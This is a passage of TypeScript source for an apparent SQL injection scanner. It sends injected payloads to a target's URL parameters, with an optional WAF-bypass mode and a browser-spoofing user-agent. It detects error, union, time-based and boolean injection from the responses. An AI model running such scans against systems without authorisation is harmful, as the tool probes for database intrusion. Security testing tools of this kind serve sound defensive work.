+   564→   564→        console.log(`[${scanId}] Found ${formParams.length} form inputs`);
+   565→   565→      }
+   566→   566→
+   567→   567→      // Update progress with totals
+   568→   568→      this.updateProgress(scanId, 'scanning', '', 0, paramsToTest.length, 0);
+   569→   569→
+   570→   570→      let testedPayloads = 0;
+   571→   571→      let totalRequests = this.requestLog.length;
+   572→   572→
+   573→   573→      // Step 5: Test each parameter with real payloads
+   574→   574→      for (let paramIdx = 0; paramIdx < paramsToTest.length; paramIdx++) {
+   575→   575→        const param = paramsToTest[paramIdx];
+   576→   576→        
+   577→   577→        this.updateProgress(
+   578→   578→          scanId, 
+   579→   579→          'scanning', 
+   580→   580→          param.name, 
+   581→   581→          paramIdx, 
+   582→   582→          paramsToTest.length, 
+   583→   583→          testedPayloads
+   584→   584→        );
+   585→   585→
+   586→   586→        console.log(`[${scanId}] Testing parameter: ${param.name}`);
+   587→   587→
+   588→   588→        // Select relevant payloads based on configuration
+   589→   589→        const relevantPayloads = this.selectRelevantPayloads(
+   590→   590→          param.name, 
+   591→   591→          request.scanTypes,
+   592→   592→          request.maxPayloadsPerParam || 30,
+   593→   593→          request.enableWafBypass && wafDetected
+   594→   594→        );
+   595→   595→        
+   596→   596→        console.log(`[${scanId}] Selected ${relevantPayloads.length} payloads for ${param.name}`);
+   597→   597→
+   598→   598→        // Get baseline response for this parameter
+   599→   599→        const baselineResponse = await this.getBaselineResponse(url, param, request.method || 'GET');
+   600→   600→
+   601→   601→        for (const payload of relevantPayloads) {
+   602→   602→          testedPayloads++;
+   603→   603→          
+   604→   604→          this.updateProgress(
+   605→   605→            scanId, 
+   606→   606→            'scanning', 
+   607→   607→            param.name, 
+   608→   608→            paramIdx, 
+   609→   609→            paramsToTest.length, 
+   610→   610→            testedPayloads
+   611→   611→          );
+   612→   612→
+   613→   613→          // Rate limiting
+   614→   614→          await this.enforceRateLimit();
+   615→   615→
+   616→   616→          try {
+   617→   617→            const result = await this.testParameterWithRealRequest(
+   618→   618→              url, 
+   619→   619→              param, 
+   620→   620→              payload, 
+   621→   621→              request.method || 'GET',
+   622→   622→              baselineResponse
+   623→   623→            );
+   624→   624→            
+   625→   625→            if (result) {
+   626→   626→              vulnerabilities.push(result);
+   627→   627→              console.log(`[${scanId}] VULNERABILITY FOUND: ${result.type} in ${result.parameter} (${result.confidence}% confidence)`);
+   628→   628→              
+   629→   629→              // If critical vulnerability found with high confidence, we can stop testing this parameter
+   630→   630→              if (result.severity === 'critical' && result.confidence > 90) {
+   631→   631→                console.log(`[${scanId}] Critical vulnerability confirmed, moving to next parameter`);
+   632→   632→                break;
+   633→   633→              }
+   634→   634→            }
+   635→   635→            
+   636→   636→            totalRequests = this.requestLog.length;
+   637→   637→          } catch (error) {
+   638→   638→            // Log error but continue testing
+   639→   639→            const errorMsg = error instanceof Error ? error.message : 'Unknown error';
+   640→   640→            console.log(`[${scanId}] Error testing payload ${payload.id}: ${errorMsg}`);
+   641→   641→            continue;
+   642→   642→          }
+   643→   643→        }
+   644→   644→
+   645→   645→        // Test header-based injection (limited)
+   646→   646→        if (request.headers !== false && paramIdx < 2) {
+   647→   647→          const headerResults = await this.testHeadersReal(url, param.value, request);
+   648→   648→          vulnerabilities.push(...headerResults);
+   649→   649→        }
+   650→   650→      }
+   651→   651→
+   652→   652→      // Finalize progress
+   653→   653→      this.updateProgress(scanId, 'complete', '', paramsToTest.length, paramsToTest.length, testedPayloads);
+   654→   654→
+   655→   655→      const duration = Date.now() - startTime;
+   656→   656→      console.log(`[${scanId}] Scan completed in ${duration}ms. Found ${vulnerabilities.length} vulnerabilities.`);
+   657→   657→      
+   658→   658→      return {
+   659→   659→        success: true,
+   660→   660→        target: request.target,
+   661→   661→        timestamp: new Date().toISOString(),
+   662→   662→        duration,
+   663→   663→        vulnerabilities,
+   664→   664→        summary: this.calculateSummary(vulnerabilities),
+   665→   665→        databaseFingerprint,
+   666→   666→        scannedParameters: paramsToTest.length,
+   667→   667→        testedPayloads,
+   668→   668→        totalRequests: this.requestLog.length,
+   669→   669→        wafDetected,
+   670→   670→        targetReachable: true,
+   671→   671→        progress: this.activeScans.get(scanId)
+   672→   672→      };
+   673→   673→
+   674→   674→    } catch (error) {
+   675→   675→      const errorMsg = error instanceof Error ? error.message : 'Unknown error';
+   676→   676→      console.error(`[${scanId}] Scan error: ${errorMsg}`);
+   677→   677→      
+   678→   678→      return {
+   679→   679→        success: false,
+   680→   680→        target: request.target,
+   681→   681→        timestamp: new Date().toISOString(),
+   682→   682→        duration: Date.now() - startTime,
+   683→   683→        vulnerabilities: [],
+   684→   684→        summary: { totalVulns: 0, critical: 0, high: 0, medium: 0, low: 0 },
+   685→   685→        scannedParameters: 0,
+   686→   686→        testedPayloads: 0,
+   687→   687→        totalRequests: this.requestLog.length,
+   688→   688→        targetReachable: false,
+   689→   689→        error: errorMsg
+   690→   690→      };
+   691→   691→    } finally {
+   692→   692→      // Clean up progress after some time
+   693→   693→      setTimeout(() => this.activeScans.delete(scanId), 60000);
+   694→   694→    }
+   695→   695→  }
+   696→   696→
+   697→   697→  /**
+   698→   698→   * Check if the target URL is reachable
+   699→   699→   */
+   700→   700→  private async checkTargetReachable(url: string): Promise<boolean> {
+   701→   701→    try {
+   702→   702→      const response = await this.sendRealRequest(url, 'GET', undefined, 5000);
+   703→   703→      // Consider it reachable if we get any response (including 404, 500, etc.)
+   704→   704→      return response.status !== 0;
+   705→   705→    } catch (error) {
+   706→   706→      console.log(`Target reachability check failed: ${error instanceof Error ? error.message : 'Unknown error'}`);
+   707→   707→      return false;
+   708→   708→    }
+   709→   709→  }
+   710→   710→
+   711→   711→  /**
+   712→   712→   * Send a REAL HTTP request using Bun's fetch()
+   713→   713→   */
+   714→   714→  private async sendRealRequest(
+   715→   715→    url: string,
+   716→   716→    method: string = 'GET',
+   717→   717→    customHeaders?: Record<string, string>,
+   718→   718→    customTimeout?: number,
+   719→   719→    body?: string
+   720→   720→  ): Promise<{ status: number; headers: Headers; body?: string; responseTime: number }> {
+   721→   721→    
+   722→   722→    const controller = new AbortController();
+   723→   723→    const timeout = customTimeout || this.timeout;
+   724→   724→    const timeoutId = setTimeout(() => controller.abort(), timeout);
+   725→   725→    const startTime = performance.now();
+   726→   726→    
+   727→   727→    try {
+   728→   728→      const headers: Record<string, string> = {
+   729→   729→        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+   730→   730→        'Accept-Language': 'en-US,en;q=0.5',
+   731→   731→        'Accept-Encoding': 'gzip, deflate',
+   732→   732→        'Connection': 'keep-alive',
+   733→   733→        'Cache-Control': 'no-cache',
+   734→   734→        'Pragma': 'no-cache',
+   735→   735→        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+   736→   736→        ...customHeaders
+   737→   737→      };
+   738→   738→
+   739→   739→      const fetchOptions: RequestInit = {
+   740→   740→        method,
+   741→   741→        headers,
+   742→   742→        signal: controller.signal,
+   743→   743→        redirect: 'manual'
+   744→   744→      };
+   745→   745→
+   746→   746→      if (body && (method === 'POST' || method === 'PUT')) {
+   747→   747→        headers['Content-Type'] = 'application/x-www-form-urlencoded';
+   748→   748→        fetchOptions.body = body;
+   749→   749→      }
+   750→   750→
+   751→   751→      const response = await fetch(url, fetchOptions);
+   752→   752→      const responseText = await response.text();
+   753→   753→      const responseTime = Math.round(performance.now() - startTime);
+   754→   754→      
+   755→   755→      clearTimeout(timeoutId);
+   756→   756→
+   757→   757→      // Log the request
+   758→   758→      const logEntry: RequestLog = {
+   759→   759→        timestamp: new Date().toISOString(),
+   760→   760→        url,
+   761→   761→        method,
+   762→   762→        statusCode: response.status,
+   763→   763→        responseTime
+   764→   764→      };
+   765→   765→      this.requestLog.push(logEntry);
+   766→   766→      
+   767→   767→      // Keep only last 1000 log entries
+   768→   768→      if (this.requestLog.length > 1000) {
+   769→   769→        this.requestLog = this.requestLog.slice(-1000);
+   770→   770→      }
+   771→   771→
+   772→   772→      return {
+   773→   773→        status: response.status,
+   774→   774→        headers: response.headers,
+   775→   775→        body: responseText,
+   776→   776→        responseTime
+   777→   777→      };
+   778→   778→    } catch (error) {
+   779→   779→      clearTimeout(timeoutId);
+   780→   780→      const responseTime = Math.round(performance.now() - startTime);
+   781→   781→      
+   782→   782→      // Log failed request
+   783→   783→      this.requestLog.push({
+   784→   784→        timestamp: new Date().toISOString(),
+   785→   785→        url,
+   786→   786→        method,
+   787→   787→        statusCode: 0,
+   788→   788→        responseTime
+   789→   789→      });
+   790→   790→
+   791→   791→      throw error;
+   792→   792→    }
+   793→   793→  }
+   794→   794→
+   795→   795→  /**
+   796→   796→   * Get baseline response for comparison
+   797→   797→   */
+   798→   798→  private async getBaselineResponse(
+   799→   799→    url: URL,
+   800→   800→    param: { name: string; value: string },
+   801→   801→    method: string
+   802→   802→  ): Promise<{ status: number; body: string; responseTime: number }> {
+   803→   803→    try {
+   804→   804→      const response = await this.sendRealRequest(url.toString(), method);
+   805→   805→      return {
+   806→   806→        status: response.status,
+   807→   807→        body: response.body || '',
+   808→   808→        responseTime: response.responseTime
+   809→   809→      };
+   810→   810→    } catch (error) {
+   811→   811→      return { status: 0, body: '', responseTime: 0 };
+   812→   812→    }
+   813→   813→  }
+   814→   814→
+   815→   815→  /**
+   816→   816→   * Test a parameter with a specific payload using REAL HTTP request
+   817→   817→   */
+   818→   818→  private async testParameterWithRealRequest(
+   819→   819→    url: URL,
+   820→   820→    param: { name: string; value: string },
+   821→   821→    payload: Payload,
+   822→   822→    method: string,
+   823→   823→    baseline: { status: number; body: string; responseTime: number }
+   824→   824→  ): Promise<RealVulnerability | null> {
+   825→   825→
+   826→   826→    // Create test URL with injected payload
+   827→   827→    const testUrl = new URL(url.toString());
+   828→   828→    
+   829→   829→    if (method === 'GET') {
+   830→   830→      testUrl.searchParams.set(param.name, param.value + payload.payload);
+   831→   831→    }
+   832→   832→
+   833→   833→    // Send test request and measure REAL response
+   834→   834→    const startTime = performance.now();
+   835→   835→    const testResponse = await this.sendRealRequest(testUrl.toString(), method);
+   836→   836→    const actualResponseTime = Math.round(performance.now() - startTime);
+   837→   837→
+   838→   838→    // Analyze based on payload category
+   839→   839→    switch (payload.category) {
+   840→   840→      case 'error-based':
+   841→   841→      case 'union-based':
+   842→   842→      case 'stacked':
+   843→   843→      case 'waf-bypass':
+   844→   844→        return this.analyzeErrorBasedResponse(baseline, testResponse, payload, param, testUrl.toString(), method);
+   845→   845→      
+   846→   846→      case 'time-based':
+   847→   847→        return this.analyzeTimeBasedResponse(baseline, testResponse, payload, param, testUrl.toString(), method, actualResponseTime);
+   848→   848→      
+   849→   849→      case 'boolean-based':
+   850→   850→        return this.analyzeBooleanBasedResponse(baseline, testResponse, payload, param, testUrl.toString(), method);
+   851→   851→      
+   852→   852→      case 'header-based':
+   853→   853→        // Handled separately
+   854→   854→        return null;
+   855→   855→      
+   856→   856→      default:
+   857→   857→        // For unknown categories, do general analysis
+   858→   858→        return this.analyzeErrorBasedResponse(baseline, testResponse, payload, param, testUrl.toString(), method);
+   859→   859→    }
+   860→   860→  }
+   861→   861→
+   862→   862→  /**
+   863→   863→   * Analyze response for ERROR-BASED SQL injection indicators
+   864→   864→   */
+   865→   865→  private analyzeErrorBasedResponse(
+   866→   866→    baseline: { status: number; body: string; responseTime: number },
+   867→   867→    testResponse: { status: number; headers: Headers; body?: string; responseTime: number },
+   868→   868→    payload: Payload,
+   869→   869→    param: { name: string; value: string },
+   870→   870→    testUrl: string,
+   871→   871→    method: string
+   872→   872→  ): RealVulnerability | null {
+   873→   873→    
+   874→   874→    const testBody = testResponse.body || '';
+   875→   875→    
+   876→   876→    // Check for SQL error patterns in the REAL response
+   877→   877→    const errorAnalysis = this.checkForSQLErrors(testBody);
+   878→   878→    
+   879→   879→    if (errorAnalysis.hasError) {
+   880→   880→      return {
+   881→   881→        id: `sqli-${Date.now()}-${Math.random().toString(36).substring(2, 11)}`,
+   882→   882→        type: payload.category === 'union-based' ? 'union-based' : 
+   883→   883→              payload.category === 'stacked' ? 'stacked' : 'error-based',
+   884→   884→        parameter: param.name,
+   885→   885→        payload: payload.payload,
+   886→   886→        url: testUrl,
+   887→   887→        method,
+   888→   888→        evidence: {
+   889→   889→          requestHeaders: {},
+   890→   890→          responseStatus: testResponse.status,
+   891→   891→          responseBodySnippet: errorAnalysis.evidenceSnippet,
+   892→   892→          errorPattern: errorAnalysis.matchedPattern,
+   893→   893→          baselineLength: baseline.body.length,
+   894→   894→          testLength: testBody.length
+   895→   895→        },
+   896→   896→        confidence: Math.round(errorAnalysis.confidence * 100),
+   897→   897→        severity: payload.severity === 'info' ? 'low' : payload.severity,
+   898→   898→        database: errorAnalysis.database,
+   899→   899→        remediation: this.getRemediation(payload.category),
+   900→   900→        timestamp: new Date().toISOString()
+   901→   901→      };
+   902→   902→    }
+   903→   903→
+   904→   904→    // Check for UNION-specific indicators
+   905→   905→    if (payload.category === 'union-based' || payload.payload.toUpperCase().includes('UNION')) {
+   906→   906→      const unionAnalysis = this.checkForUnionIndicators(testBody, baseline.body);
+   907→   907→      if (unionAnalysis.detected) {
+   908→   908→        return {
+   909→   909→          id: `sqli-${Date.now()}-${Math.random().toString(36).substring(2, 11)}`,
+   910→   910→          type: 'union-based',
+   911→   911→          parameter: param.name,
+   912→   912→          payload: payload.payload,
+   913→   913→          url: testUrl,
+   914→   914→          method,
+   915→   915→          evidence: {
+   916→   916→            requestHeaders: {},
+   917→   917→            responseStatus: testResponse.status,
+   918→   918→            responseBodySnippet: unionAnalysis.evidence,
+   919→   919→            baselineLength: baseline.body.length,
+   920→   920→            testLength: testBody.length
+   921→   921→          },
+   922→   922→          confidence: Math.round(unionAnalysis.confidence * 100),
+   923→   923→          severity: payload.severity === 'info' ? 'low' : payload.severity,
+   924→   924→          remediation: this.getRemediation('union-based'),
+   925→   925→          timestamp: new Date().toISOString()
+   926→   926→        };
+   927→   927→      }
+   928→   928→    }
+   929→   929→
+   930→   930→    return null;
+   931→   931→  }
+   932→   932→
+   933→   933→  /**
+   934→   934→   * Analyze response for TIME-BASED SQL injection indicators with REAL timing
+   935→   935→   */
+   936→   936→  private analyzeTimeBasedResponse(
+   937→   937→    baseline: { status: number; body: string; responseTime: number },
+   938→   938→    testResponse: { status: number; headers: Headers; body?: string; responseTime: number },
+   939→   939→    payload: Payload,
+   940→   940→    param: { name: string; value: string },
+   941→   941→    testUrl: string,
+   942→   942→    method: string,
+   943→   943→    actualResponseTime: number
+   944→   944→  ): RealVulnerability | null {
+   945→   945→    
+   946→   946→    // Use the actual measured response time
+   947→   947→    const timeDiff = testResponse.responseTime - baseline.responseTime;
+   948→   948→    
+   949→   949→    // Calculate expected delay based on payload
+   950→   950→    let expectedDelay = TIME_BASED_THRESHOLDS.SLEEP_TIME;
+   951→   951→    if (payload.payload.toLowerCase().includes('sleep(5)') || 
+   952→   952→        payload.payload.toLowerCase().includes('pg_sleep(5)') ||
+   953→   953→        payload.payload.toLowerCase().includes("delay '0:0:5'") ||
+   954→   954→        payload.payload.toLowerCase().includes("'a',5)")) {
+   955→   955→      expectedDelay = 4500; // 5 seconds minus overhead
+   956→   956→    } else if (payload.payload.toLowerCase().includes('benchmark')) {
+   957→   957→      expectedDelay = 2000; // BENCHMARK varies more
+   958→   958→    }
+   959→   959→
+   960→   960→    // Check if response took significantly longer than baseline
+   961→   961→    const minThreshold = TIME_BASED_THRESHOLDS.MIN_THRESHOLD;
+   962→   962→    const variance = TIME_BASED_THRESHOLDS.VARIANCE_ALLOWANCE;
+   963→   963→    
+   964→   964→    // Time-based detection: response should be significantly delayed
+   965→   965→    if (timeDiff >= minThreshold && timeDiff <= (expectedDelay + variance)) {
+   966→   966→      // Strong indicator of time-based injection
+   967→   967→      const confidence = timeDiff >= expectedDelay - 500 ? 0.92 : 0.75;
+   968→   968→      
+   969→   969→      return {
+   970→   970→        id: `sqli-time-${Date.now()}-${Math.random().toString(36).substring(2, 11)}`,
+   971→   971→        type: 'time-based',
+   972→   972→        parameter: param.name,
+   973→   973→        payload: payload.payload,
+   974→   974→        url: testUrl,
+   975→   975→        method,
+   976→   976→        evidence: {
+   977→   977→          requestHeaders: {},
+   978→   978→          responseStatus: testResponse.status,
+   979→   979→          responseBodySnippet: `[TIME-BASED DETECTION] Baseline: ${baseline.responseTime}ms, Test: ${testResponse.responseTime}ms, Difference: ${timeDiff}ms`,
+   980→   980→          timeDifference: timeDiff,
+   981→   981→          baselineLength: baseline.body.length,
+   982→   982→          testLength: (testResponse.body || '').length
+   983→   983→        },
+   984→   984→        confidence: Math.round(confidence * 100),
+   985→   985→        severity: 'high',
+   986→   986→        remediation: this.getRemediation('time-based'),
+   987→   987→        timestamp: new Date().toISOString()
+   988→   988→      };
+   989→   989→    }
+   990→   990→
+   991→   991→    // Also check for moderate delays that could indicate injection
+   992→   992→    if (timeDiff >= minThreshold / 2 && timeDiff < minThreshold) {
+   993→   993→      // Possible but less confident - could be network variance
+   994→   994→      // We don't report these unless multiple tests confirm
+   995→   995→      return null;
+   996→   996→    }
+   997→   997→
+   998→   998→    return null;
+   999→   999→  }
+  1000→  1000→
+  1001→  1001→  /**
+  1002→  1002→   * Analyze response for BOOLEAN-BASED SQL injection indicators
+  1003→  1003→   */
+  1004→  1004→  private analyzeBooleanBasedResponse(
+  1005→  1005→    baseline: { status: number; body: string; responseTime: number },
+  1006→  1006→    testResponse: { status: number; body?: string; responseTime: number },
+  1007→  1007→    payload: Payload,
+  1008→  1008→    param: { name: string; value: string },
+  1009→  1009→    testUrl: string,
+  1010→  1010→    method: string
+  1011→  1011→  ): RealVulnerability | null {
+  1012→  1012→    
+  1013→  1013→    const testBody = testResponse.body || '';
+  1014→  1014→    const baselineBody = baseline.body;
+  1015→  1015→    
+  1016→  1016→    // Compare response characteristics
+  1017→  1017→    const lengthDiff = Math.abs(testBody.length - baselineBody.length);
+  1018→  1018→    const lengthRatio = baselineBody.length > 0 ? lengthDiff / baselineBody.length : 0;
+  1019→  1019→    
+  1020→  1020→    // Status code differences can indicate different application behavior
+  1021→  1021→    const statusChanged = baseline.status !== testResponse.status;
+  1022→  1022→    
+  1023→  1023→    // For boolean-based, we need to compare TRUE vs FALSE conditions
+  1024→  1024→    // This requires paired testing, which we handle by detecting significant differences
+  1025→  1025→    
+  1026→  1026→    // Significant content length difference (>20%) indicates different query results
+  1027→  1027→    if (lengthRatio > 0.2 && lengthDiff > 50) {
+  1028→  1028→      // Check if this looks like a true/false condition difference
+  1029→  1029→      const isTrueCondition = payload.payload.toLowerCase().includes('=1') || 
+  1030→  1030→                              payload.payload.toLowerCase().includes("='1'") ||
+  1031→  1031→                              payload.payload.toLowerCase().includes("='a'");
+  1032→  1032→      const isFalseCondition = payload.payload.toLowerCase().includes('=2') || 
+  1033→  1033→                               payload.payload.toLowerCase().includes("='2'") ||
+  1034→  1034→                               payload.payload.toLowerCase().includes("='b'");
+  1035→  1035→      
+  1036→  1036→      if (isTrueCondition || isFalseCondition) {
+  1037→  1037→        return {
+  1038→  1038→          id: `sqli-bool-${Date.now()}-${Math.random().toString(36).substring(2, 11)}`,
+  1039→  1039→          type: 'boolean-based',
+  1040→  1040→          parameter: param.name,
+  1041→  1041→          payload: payload.payload,
+  1042→  1042→          url: testUrl,
+  1043→  1043→          method,
+  1044→  1044→          evidence: {
+  1045→  1045→            requestHeaders: {},
+  1046→  1046→            responseStatus: testResponse.status,
+  1047→  1047→            responseBodySnippet: testBody.substring(0, 300),
+  1048→  1048→            lengthDifference: lengthDiff,
+  1049→  1049→            baselineLength: baselineBody.length,
+  1050→  1050→            testLength: testBody.length
+  1051→  1051→          },
+  1052→  1052→          confidence: Math.round(Math.min(lengthRatio * 100, 0.85) * 100),
+  1053→  1053→          severity: 'high',
+  1054→  1054→          remediation: this.getRemediation('boolean-based'),
+  1055→  1055→          timestamp: new Date().toISOString()
+  1056→  1056→        };
+  1057→  1057→      }
+  1058→  1058→    }
+  1059→  1059→
+  1060→  1060→    // Check for content differences even with similar lengths
+  1061→  1061→    if (!statusChanged && lengthRatio < 0.1) {
+  1062→  1062→      // Content might have subtle differences
+  1063→  1063→      const contentChanged = this.hasContentDifference(baselineBody, testBody);
+  1064→  1064→      if (contentChanged) {
+  1065→  1065→        return {
+  1066→  1066→          id: `sqli-bool-${Date.now()}-${Math.random().toString(36).substring(2, 11)}`,
+  1067→  1067→          type: 'boolean-based',
+  1068→  1068→          parameter: param.name,
+  1069→  1069→          payload: payload.payload,
+  1070→  1070→          url: testUrl,
+  1071→  1071→          method,
+  1072→  1072→          evidence: {
+  1073→  1073→            requestHeaders: {},
+  1074→  1074→            responseStatus: testResponse.status,
+  1075→  1075→            responseBodySnippet: testBody.substring(0, 300),
+  1076→  1076→            lengthDifference: lengthDiff,
+  1077→  1077→            baselineLength: baselineBody.length,
+  1078→  1078→            testLength: testBody.length
+  1079→  1079→          },
+  1080→  1080→          confidence: 65,
+  1081→  1081→          severity: 'medium',
+  1082→  1082→          remediation: this.getRemediation('boolean-based'),
+  1083→  1083→          timestamp: new Date().toISOString()
+  1084→  1084→        };
+  1085→  1085→      }
+  1086→  1086→    }
+  1087→  1087→
+  1088→  1088→    return null;
+  1089→  1089→  }
+  1090→  1090→
+  1091→  1091→  /**
+  1092→  1092→   * Check for SQL errors in response body
+  1093→  1093→   */
+  1094→  1094→  private checkForSQLErrors(body: string): { 
+  1095→  1095→    hasError: boolean; 
+  1096→  1096→    matchedPattern?: string; 
+  1097→  1097→    confidence: number;
+  1098→  1098→    database?: string;
+  1099→  1099→    evidenceSnippet: string;
+  1100→  1100→  } {
+  1101→  1101→    
+  1102→  1102→    for (const entry of SQL_ERROR_PATTERNS) {
+  1103→  1103→      if (entry.pattern.test(body)) {
+  1104→  1104→        // Extract surrounding context as evidence
+  1105→  1105→        const match = body.match(entry.pattern);
+  1106→  1106→        const matchStr = match?.[0] || '';
+  1107→  1107→        const idx = body.indexOf(matchStr);
+  1108→  1108→        const start = Math.max(0, idx - 50);
+  1109→  1109→        const end = Math.min(body.length, idx + matchStr.length + 100);
+  1110→  1110→        const snippet = body.substring(start, end).replace(/\s+/g, ' ').trim();
+  1111→  1111→        
+  1112→  1112→        return {
+  1113→  1113→          hasError: true,
+  1114→  1114→          matchedPattern: entry.pattern.source,
+  1115→  1115→          confidence: entry.confidence,
+  1116→  1116→          database: entry.database !== 'unknown' ? entry.database : undefined,
+  1117→  1117→          evidenceSnippet: snippet
+  1118→  1118→        };
+  1119→  1119→      }
+  1120→  1120→    }
+  1121→  1121→    
+  1122→  1122→    return { hasError: false, confidence: 0, evidenceSnippet: '' };
+  1123→  1123→  }
+  1124→  1124→
+  1125→  1125→  /**
+  1126→  1126→   * Check for UNION-based injection indicators
+  1127→  1127→   */
+  1128→  1128→  private checkForUnionIndicators(testBody: string, baselineBody: string): {
+  1129→  1129→    detected: boolean;
+  1130→  1130→    confidence: number;
+  1131→  1131→    evidence: string;
+  1132→  1132→  } {
+  1133→  1133→    
+  1134→  1134→    // Look for data that appears in test response but not in baseline
+  1135→  1135→    const unionIndicators = [
+  1136→  1136→      /\b\d{4}-\d{2}-\d{2}\b/,  // Dates that might come from DB
+  1137→  1137→      /version\(\)/i,
+  1138→  1138→      /@@version/i,
+  1139→  1139→      /database\(\)/i,
+  1140→  1140→      /user\(\)/i,
+  1141→  1141→      /current_user/i,
+  1142→  1142→      /current_database/i,
+  1143→  1143→      /information_schema/i,
+  1144→  1144→      /@@datadir/i,
+  1145→  1145→      /@@hostname/i,
+  1146→  1146→      /DB_NAME\(\)/i,
+  1147→  1147→      /@@SERVERNAME/i,
+  1148→  1148→      /FROM\s+DUAL/i,
+  1149→  1149→      /pg_shadow/i,
+  1150→  1150→      /sqlite_master/i,
+  1151→  1151→      /sysobjects/i,
+  1152→  1152→      /syslogins/i,
+  1153→  1153→      /ALL_TAB_COLUMNS/i,
+  1154→  1154→      /dba_users/i,
+  1155→  1155→    ];
+  1156→  1156→
+  1157→  1157→    for (const pattern of unionIndicators) {
+  1158→  1158→      if (pattern.test(testBody) && !pattern.test(baselineBody)) {
+  1159→  1159→        const match = testBody.match(pattern);
+  1160→  1160→        const idx = testBody.indexOf(match?.[0] || '');
+  1161→  1161→        const start = Math.max(0, idx - 30);
+  1162→  1162→        const end = Math.min(testBody.length, idx + (match?.[0]?.length || 0) + 50);
+  1163→  1163→        
+  1164→  1164→        return {
+  1165→  1165→          detected: true,
+  1166→  1166→          confidence: 0.85,
+  1167→  1167→          evidence: testBody.substring(start, end).replace(/\s+/g, ' ').trim()
+  1168→  1168→        };
+  1169→  1169→      }
+  1170→  1170→    }
+  1171→  1171→
+  1172→  1172→    // Check for numeric column output pattern (1, 2, 3 style)
+  1173→  1173→    const numericPattern = /^[\s\S]*?(\d+,\s*\d+,\s*\d+)/;
+  1174→  1174→    const numMatch = testBody.match(numericPattern);
+  1175→  1175→    if (numMatch && !baselineBody.match(numericPattern)) {
+  1176→  1176→      return {
+  1177→  1177→        detected: true,
+  1178→  1178→        confidence: 0.7,
+  1179→  1179→        evidence: `Numeric column pattern detected: ${numMatch[1]}`
+  1180→  1180→      };
+  1181→  1181→    }
+  1182→  1182→
+  1183→  1183→    return { detected: false, confidence: 0, evidence: '' };
+  1184→  1184→  }
+  1185→  1185→
+  1186→  1186→  /**
+  1187→  1187→   * Check for content differences between baseline and test
+  1188→  1188→   */
+  1189→  1189→  private hasContentDifference(baseline: string, test: string): boolean {
+  1190→  1190→    // Simple hash-like comparison of content structure
+  1191→  1191→    // Remove dynamic elements like timestamps, tokens, etc.
+  1192→  1192→    const normalize = (str: string) => str
+  1193→  1193→      .replace(/\d{4}-\d{2}-\d{2}[T ]\d{2}:\d{2}:\d{2}/g, '[TIMESTAMP]')
+  1194→  1194→      .replace(/[a-f0-9]{32,}/gi, '[HASH]')
+  1195→  1195→      .replace(/token=[^&\s]*/gi, 'token=[REDACTED]')
+  1196→  1196→      .replace(/\s+/g, ' ')
+  1197→  1197→      .trim();
+  1198→  1198→
+  1199→  1199→    const normalizedBase = normalize(baseline);
+  1200→  1200→    const normalizedTest = normalize(test);
+  1201→  1201→
+  1202→  1202→    // If normalized strings differ significantly, there's a content change
+  1203→  1203→    if (normalizedBase === normalizedTest) return false;
+  1204→  1204→    
+  1205→  1205→    // Levenshtein-like simple comparison
+  1206→  1206→    const diffRatio = this.stringSimilarity(normalizedBase, normalizedTest);
+  1207→  1207→    return diffRatio < 0.95;
+  1208→  1208→  }
+  1209→  1209→
+  1210→  1210→  /**
+  1211→  1211→   * Simple string similarity calculation
+  1212→  1212→   */
+  1213→  1213→  private stringSimilarity(a: string, b: string): number {
+  1214→  1214→    if (a === b) return 1;
+  1215→  1215→    if (a.length === 0 || b.length === 0) return 0;
+  1216→  1216→    
+  1217→  1217→    const longer = a.length > b.length ? a : b;
+  1218→  1218→    const shorter = a.length > b.length ? b : a;
+  1219→  1219→    
+  1220→  1220→    if (longer.length === 0) return 1;
+  1221→  1221→    
+  1222→  1222→    const editDistance = this.levenshteinDistance(longer, shorter);
+  1223→  1223→    return (longer.length - editDistance) / longer.length;
+  1224→  1224→  }
+  1225→  1225→
+  1226→  1226→  /**
+  1227→  1227→   * Calculate Levenshtein distance
+  1228→  1228→   */
+  1229→  1229→  private levenshteinDistance(a: string, b: string): number {
+  1230→  1230→    const matrix: number[][] = [];
+  1231→  1231→    
+  1232→  1232→    for (let i = 0; i <= a.length; i++) {
+  1233→  1233→      matrix[i] = [i];
+  1234→  1234→    }
+  1235→  1235→    for (let j = 0; j <= b.length; j++) {
+  1236→  1236→      matrix[0][j] = j;
+  1237→  1237→    }
+  1238→  1238→    
+  1239→  1239→    for (let i = 1; i <= a.length; i++) {
+  1240→  1240→      for (let j = 1; j <= b.length; j++) {
+  1241→  1241→        const cost = a[i - 1] === b[j - 1] ? 0 : 1;
+  1242→  1242→        matrix[i][j] = Math.min(
+  1243→  1243→          matrix[i - 1][j] + 1,
+  1244→  1244→          matrix[i][j - 1] + 1,
+  1245→  1245→          matrix[i - 1][j - 1] + cost
+  1246→  1246→        );
+  1247→  1247→      }
+  1248→  1248→    }
+  1249→  1249→    
+  1250→  1250→    return matrix[a.length][b.length];
+  1251→  1251→  }
+  1252→  1252→
+  1253→  1253→  /**
+  1254→  1254→   * Detect WAF from response headers and body
+  1255→  1255→   */
+  1256→  1256→  private detectWAF(body: string, headers: Headers): { detected: boolean; name?: string } {
+  1257→  1257→    // Check response headers first
+  1258→  1258→    const headerStr = JSON.stringify(Object.fromEntries(headers.entries()));
+  1259→  1259→    
+  1260→  1260→    for (const waf of WAF_PATTERNS) {
+  1261→  1261→      for (const pattern of waf.patterns) {
+  1262→  1262→        if (pattern.test(headerStr)) {
+  1263→  1263→          return { detected: true, name: waf.name };
+  1264→  1264→        }
+  1265→  1265→      }
+  1266→  1266→    }
+  1267→  1267→    
+  1268→  1268→    // Check response body
+  1269→  1269→    for (const waf of WAF_PATTERNS) {
+  1270→  1270→      for (const pattern of waf.patterns) {
+  1271→  1271→        if (pattern.test(body)) {
+  1272→  1272→          return { detected: true, name: waf.name };
+  1273→  1273→        }
+  1274→  1274→      }
+  1275→  1275→    }
+  1276→  1276→    
+  1277→  1277→    return { detected: false };
+  1278→  1278→  }
+  1279→  1279→
+  1280→  1280→  /**
+  1281→  1281→   * Fingerprint database using REAL error triggering
+  1282→  1282→   */
+  1283→  1283→  private async fingerprintDatabaseReal(url: URL): Promise<string | undefined> {
+  1284→  1284→    try {
+  1285→  1285→      const params = Array.from(url.searchParams.keys());
+  1286→  1286→      if (params.length === 0) return undefined;
+  1287→  1287→      
